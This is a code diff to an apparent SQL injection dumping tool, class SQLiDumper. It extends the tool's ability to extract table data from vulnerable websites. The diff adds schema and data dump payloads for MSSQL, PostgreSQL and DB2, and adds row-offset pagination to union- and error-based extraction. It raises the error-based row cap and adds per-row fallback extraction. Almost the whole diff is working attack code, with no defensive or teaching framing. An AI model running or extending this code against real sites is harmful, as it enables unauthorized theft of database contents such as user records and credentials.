@@ -196,10 +196,20 @@ class SQLiDumper:
             "FROM information_schema.columns "
             "WHERE table_catalog=DB_NAME() FOR XML PATH('')),1,0,'')"
         ),
+        # v7.2 D5: MSSQL data-level DIOS
+        "mssql_data": (
+            "STUFF((SELECT CHAR(60)+CHAR(98)+CHAR(114)+CHAR(62)+"
+            "{columns} FROM {table} FOR XML PATH('')),1,0,'')"
+        ),
         "postgresql": (
             "array_to_string(ARRAY(SELECT table_name||'::'||column_name "
             "FROM information_schema.columns "
             "WHERE table_catalog=current_database()),chr(10))"
+        ),
+        # v7.2 D5: PostgreSQL data-level DIOS
+        "postgresql_data": (
+            "array_to_string(ARRAY(SELECT {columns} "
+            "FROM {table} LIMIT {limit}),chr(10))"
         ),
         # Oracle DIOS — uses DBMS_XMLGEN to dump schema in one shot
         "oracle": (
@@ -219,6 +229,16 @@ class SQLiDumper:
         "sqlite_data": (
             "GROUP_CONCAT({columns},CHAR(60)||CHAR(98)||CHAR(114)||CHAR(62)) "
             "FROM {table} LIMIT {limit}"
+        ),
+        # v7.2 M1: IBM DB2 DIOS — schema extraction
+        "db2": (
+            "LISTAGG(TABNAME||'::'||COLNAME, CHR(60)||CHR(98)||CHR(114)||CHR(62)) "
+            "WITHIN GROUP (ORDER BY TABNAME, COLNAME) "
+            "FROM SYSCAT.COLUMNS WHERE TABSCHEMA=CURRENT SCHEMA"
+        ),
+        "db2_data": (
+            "LISTAGG({columns}, CHR(60)||CHR(98)||CHR(114)||CHR(62)) "
+            "WITHIN GROUP (ORDER BY 1) FROM {table} FETCH FIRST {limit} ROWS ONLY"
         ),
     }
 
@@ -1027,7 +1047,8 @@ class SQLiDumper:
         return " OR ".join(f"{c} IS NOT NULL" for c in check_cols)
 
     async def extract_data(self, sqli: SQLiResult, table: str, columns: List[str],
-                           session: aiohttp.ClientSession, limit: int = None) -> List[Dict]:
+                           session: aiohttp.ClientSession, limit: int = None,
+                           offset: int = 0) -> List[Dict]:
         """Extract actual data from a table using union or error-based injection.
         
         Args:
@@ -1036,6 +1057,7 @@ class SQLiDumper:
             columns: Columns to extract
             session: aiohttp session
             limit: Max rows to extract
+            offset: Row offset for pagination (v7.2 D9 fix)
             
         Returns:
             List of row dictionaries
@@ -1056,7 +1078,7 @@ class SQLiDumper:
         # ── Error-based extraction ──
         if sqli.injection_type == "error":
             logger.info(f"Error-based data extraction from {table} ({len(columns)} cols, limit={limit})")
-            max_err_rows = min(limit, 30)  # Error-based is slow, cap at 30
+            max_err_rows = min(limit, 200)  # v7.2 D1: Raised from 30 → 200
             
             if sqli.dbms in ("mysql", ""):
                 # Extract row by row, column by column via CONCAT
@@ -1065,7 +1087,7 @@ class SQLiDumper:
                     concat_parts = ",".join([f"IFNULL({c},'NULL')" for c in columns])
                     val = await self._error_extract(
                         sqli, session,
-                        f"SELECT CONCAT_WS(0x7c7c,{concat_parts}) FROM {table}{_nn_sql} LIMIT {row_idx},1"
+                        f"SELECT CONCAT_WS(0x7c7c,{concat_parts}) FROM {table}{_nn_sql} LIMIT {offset + row_idx},1"
                     )
                     if not val:
                         # CONCAT may be too long for error (~32 char limit), try column-by-column
@@ -1074,7 +1096,7 @@ class SQLiDumper:
                             for col in columns:
                                 cval = await self._error_extract(
                                     sqli, session,
-                                    f"SELECT IFNULL({col},'NULL') FROM {table}{_nn_sql} LIMIT {row_idx},1"
+                                    f"SELECT IFNULL({col},'NULL') FROM {table}{_nn_sql} LIMIT {offset + row_idx},1"
                                 )
                                 if cval is not None:
                                     row[col] = cval
@@ -1087,7 +1109,7 @@ class SQLiDumper:
                                     for col in columns:
                                         cv = await self._error_extract(
                                             sqli, session,
-                                            f"SELECT IFNULL({col},'NULL') FROM {table}{_nn_sql} LIMIT {ri},1"
+                                            f"SELECT IFNULL({col},'NULL') FROM {table}{_nn_sql} LIMIT {offset + ri},1"
                                         )
                                         if cv is not None:
                                             rw[col] = cv
@@ -1143,7 +1165,26 @@ class SQLiDumper:
                     )
                     val = await self._error_extract(
                         sqli, session,
-                        f"SELECT {concat_parts} FROM {table}{_nn_sql} LIMIT 1 OFFSET {row_idx}"
+                        f"SELECT {concat_parts} FROM {table}{_nn_sql} LIMIT 1 OFFSET {offset + row_idx}"
+                    )
+                    if not val:
+                        break
+                    values = val.split("||")
+                    if len(values) >= len(columns):
+                        row = {columns[i]: values[i].strip() for i in range(len(columns))}
+                        rows.append(row)
+                    await asyncio.sleep(0.2)
+
+            # v7.2 M1: DB2 error-based extraction
+            elif sqli.dbms == "db2":
+                for row_idx in range(max_err_rows):
+                    concat_parts = "||CHR(124)||CHR(124)||".join(
+                        [f"COALESCE(CAST({c} AS VARCHAR(512)),'NULL')" for c in columns]
+                    )
+                    val = await self._error_extract(
+                        sqli, session,
+                        f"SELECT {concat_parts} FROM {table}{_nn_sql} "
+                        f"FETCH FIRST 1 ROWS ONLY OFFSET {offset + row_idx} ROWS"
                     )
                     if not val:
                         break
@@ -1190,7 +1231,7 @@ class SQLiDumper:
                 
                     query = (
                         f"{prefix}UNION ALL SELECT {','.join(null_list_copy)} "
-                        f"FROM {table}{_nn_sql} LIMIT {row_idx},1{suffix}"
+                        f"FROM {table}{_nn_sql} LIMIT {offset + row_idx},1{suffix}"
                     )
                     
                     test_params = params.copy()
@@ -1225,15 +1266,25 @@ class SQLiDumper:
                     break  # Found rows with this column, stop trying others
         
         elif sqli.dbms == "mssql":
-            # MSSQL: Use FOR XML PATH
+            # MSSQL: Use FOR XML PATH with ROW_NUMBER for offset support (v7.2 D9)
             concat_cols = "+CHAR(124)+CHAR(124)+".join([f"ISNULL(CAST({c} AS VARCHAR(MAX)),'NULL')" for c in columns])
             
             for col_idx in sqli.injectable_columns:
                 null_list_copy = null_list.copy()
-                null_list_copy[col_idx] = (
-                    f"STUFF((SELECT TOP {limit} CHAR(60)+CHAR(98)+CHAR(114)+CHAR(62)+"
-                    f"{concat_cols} FROM {table}{_nn_sql} FOR XML PATH('')),1,0,'')"
-                )
+                if offset > 0:
+                    # Use ROW_NUMBER subquery for offset-based pagination
+                    _rn_cols = ",".join(columns)
+                    null_list_copy[col_idx] = (
+                        f"STUFF((SELECT CHAR(60)+CHAR(98)+CHAR(114)+CHAR(62)+"
+                        f"{concat_cols} FROM (SELECT {_rn_cols},ROW_NUMBER() OVER(ORDER BY (SELECT NULL)) AS __rn "
+                        f"FROM {table} WHERE 1=1{_nn_and}) __t WHERE __rn>{offset} AND __rn<={offset + limit} "
+                        f"FOR XML PATH('')),1,0,'')"
+                    )
+                else:
+                    null_list_copy[col_idx] = (
+                        f"STUFF((SELECT TOP {limit} CHAR(60)+CHAR(98)+CHAR(114)+CHAR(62)+"
+                        f"{concat_cols} FROM {table}{_nn_sql} FOR XML PATH('')),1,0,'')"
+                    )
                 
                 query = f"{prefix}UNION ALL SELECT {','.join(null_list_copy)}{suffix}"
                 test_params = params.copy()
@@ -1249,6 +1300,48 @@ class SQLiDumper:
                             rows.append(row)
                 if rows:
                     break
+
+            # v7.2 D3: MSSQL per-row fallback if FOR XML PATH returned nothing
+            if not rows:
+                marker_s = f"ms{random.randint(10000,99999)}"
+                marker_e = f"mx{random.randint(10000,99999)}"
+                marker_s_chr = "+".join([f"CHAR({ord(ch)})" for ch in marker_s])
+                marker_e_chr = "+".join([f"CHAR({ord(ch)})" for ch in marker_e])
+                for col_idx in sqli.injectable_columns:
+                    found_any = False
+                    for row_idx in range(limit):
+                        null_list_copy = null_list.copy()
+                        null_list_copy[col_idx] = (
+                            f"{marker_s_chr}+{concat_cols}+{marker_e_chr}"
+                        )
+                        _rn_cols = ",".join(columns)
+                        query = (
+                            f"{prefix}UNION ALL SELECT {','.join(null_list_copy)} "
+                            f"FROM (SELECT {_rn_cols},ROW_NUMBER() OVER(ORDER BY (SELECT NULL)) AS __rn "
+                            f"FROM {table} WHERE 1=1{_nn_and}) __t "
+                            f"WHERE __rn={offset + row_idx + 1}{suffix}"
+                        )
+                        test_params = params.copy()
+                        test_params[sqli.parameter] = [self._inject_value(original, query, is_replace)]
+                        test_url = scanner._build_url(base, test_params)
+                        body, _ = await scanner._fetch(test_url, session)
+                        if not body:
+                            break
+                        match = re.search(rf'{re.escape(marker_s)}(.+?){re.escape(marker_e)}', body, re.S)
+                        if not match:
+                            if row_idx == 0:
+                                break
+                            break
+                        found_any = True
+                        raw = match.group(1).strip()
+                        if not raw:
+                            break
+                        values = raw.split("||")
+                        if len(values) >= len(columns):
+                            row = {columns[i]: values[i].strip() for i in range(len(columns))}
+                            rows.append(row)
+                    if found_any:
+                        break
         
         elif sqli.dbms == "postgresql":
             # PostgreSQL: COALESCE + CAST + || concatenation
@@ -1269,7 +1362,7 @@ class SQLiDumper:
                     )
                     query = (
                         f"{prefix}UNION ALL SELECT {','.join(null_list_copy)} "
-                        f"FROM {table}{_nn_sql} LIMIT 1 OFFSET {row_idx}{suffix}"
+                        f"FROM {table}{_nn_sql} LIMIT 1 OFFSET {offset + row_idx}{suffix}"
                     )
                     test_params = params.copy()
                     test_params[sqli.parameter] = [self._inject_value(original, query, is_replace)]
@@ -1311,7 +1404,7 @@ class SQLiDumper:
                     query = (
                         f"{prefix}UNION ALL SELECT {','.join(null_list_copy)} "
                         f"FROM (SELECT {','.join(columns)}, ROWNUM rn FROM {table}{_nn_sql}) "
-                        f"WHERE rn={row_idx + 1}{suffix}"
+                        f"WHERE rn={offset + row_idx + 1}{suffix}"
                     )
                     test_params = params.copy()
                     test_params[sqli.parameter] = [self._inject_value(original, query, is_replace)]
@@ -1350,7 +1443,7 @@ class SQLiDumper:
                     )
                     query = (
                         f"{prefix}UNION ALL SELECT {','.join(null_list_copy)} "
-                        f"FROM {table}{_nn_sql} LIMIT 1 OFFSET {row_idx}{suffix}"
+                        f"FROM {table}{_nn_sql} LIMIT 1 OFFSET {offset + row_idx}{suffix}"
                     )
                     test_params = params.copy()
                     test_params[sqli.parameter] = [self._inject_value(original, query, is_replace)]
@@ -1374,6 +1467,50 @@ class SQLiDumper:
                 if found_any:
                     break
         
+        elif sqli.dbms == "db2":
+            # v7.2 M1: IBM DB2 union-based extraction
+            concat_cols = "||CHR(124)||CHR(124)||".join(
+                [f"COALESCE(CAST({c} AS VARCHAR(512)),'NULL')" for c in columns]
+            )
+            marker_s = f"db2{random.randint(10000,99999)}"
+            marker_e = f"dbx{random.randint(10000,99999)}"
+            marker_s_chr = "||".join([f"CHR({ord(ch)})" for ch in marker_s])
+            marker_e_chr = "||".join([f"CHR({ord(ch)})" for ch in marker_e])
+
+            for col_idx in sqli.injectable_columns:
+                found_any = False
+                for row_idx in range(limit):
+                    null_list_copy = null_list.copy()
+                    null_list_copy[col_idx] = (
+                        f"{marker_s_chr}||{concat_cols}||{marker_e_chr}"
+                    )
+                    query = (
+                        f"{prefix}UNION ALL SELECT {','.join(null_list_copy)} "
+                        f"FROM {table}{_nn_sql} "
+                        f"FETCH FIRST 1 ROWS ONLY OFFSET {offset + row_idx} ROWS{suffix}"
+                    )
+                    test_params = params.copy()
+                    test_params[sqli.parameter] = [self._inject_value(original, query, is_replace)]
+                    test_url = scanner._build_url(base, test_params)
+                    body, _ = await scanner._fetch(test_url, session)
+                    if not body:
+                        break
+                    match = re.search(rf'{re.escape(marker_s)}(.+?){re.escape(marker_e)}', body, re.S)
+                    if not match:
+                        if row_idx == 0:
+                            break
+                        break
+                    found_any = True
+                    raw = match.group(1).strip()
+                    if not raw:
+                        break
+                    values = raw.split("||")
+                    if len(values) >= len(columns):
+                        row = {columns[i]: values[i].strip() for i in range(len(columns))}
+                        rows.append(row)
+                if found_any:
+                    break
+
         # Filter injection echo artifacts from extracted rows
         rows = self._filter_echo_rows(rows)
         logger.info(f"Extracted {len(rows)} rows from {table} ({', '.join(columns[:5])}...)")
@@ -1393,17 +1530,24 @@ class SQLiDumper:
 
     @staticmethod
     def _is_injection_echo(value: str) -> bool:
-        """Check if a data value is actually an injection payload echo."""
-        if not value or len(value) < 5:
+        """Check if a data value is actually an injection payload echo.
+        
+        v7.2 D8: Tightened — require ≥2 keywords or single keyword at >50% of value
+        to avoid false-positive filtering of real data that contains SQL-like words.
+        """
+        if not value or len(value) < 10:
             return False
         v = value.strip()
-        # If >40% of the value is SQL keywords, it's an echo
         sql_kw_count = len(SQLiDumper._SQLI_ECHO_PATTERNS.findall(v))
-        if sql_kw_count >= 2:
+        if sql_kw_count >= 3:
             return True
-        # Single keyword but it IS the entire value
-        if sql_kw_count == 1 and len(v) < 60:
+        if sql_kw_count == 2 and len(v) < 200:
             return True
+        # Single keyword only if it dominates the value (>50% of chars)
+        if sql_kw_count == 1:
+            match = SQLiDumper._SQLI_ECHO_PATTERNS.search(v)
+            if match and len(match.group()) > len(v) * 0.5:
+                return True
         return False
 
     def _filter_echo_rows(self, rows: List[Dict]) -> List[Dict]:
@@ -2303,7 +2447,8 @@ class SQLiDumper:
                         remaining = min(remaining, max_rows_per_table - len(table_rows))
 
                     page_rows = await self.extract_data(
-                        sqli, table, extract_cols, session, limit=remaining
+                        sqli, table, extract_cols, session, limit=remaining,
+                        offset=offset  # v7.2 D9: Pass offset for proper pagination
                     )
 
                     if not page_rows:
